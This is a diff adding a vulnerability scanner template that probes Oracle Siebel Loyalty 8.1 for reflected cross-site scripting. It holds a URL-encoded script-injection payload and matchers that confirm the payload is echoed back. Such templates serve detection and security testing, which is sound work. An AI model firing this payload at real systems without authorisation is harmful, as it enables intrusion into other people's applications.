@@ -1,0 +1,33 @@
+id: oracle-siebel-xss
+info:
+  name: Oracle Siebel Loyalty 8.1 - Cross-Site Scripting
+  severity: high
+  tags:
+  - xss
+  - oracle
+  - siebel
+  - packetstorm
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/loyalty_enu/start.swe/%3E%22%3E%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - </script><script>alert(document.domain)</script>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - oracle
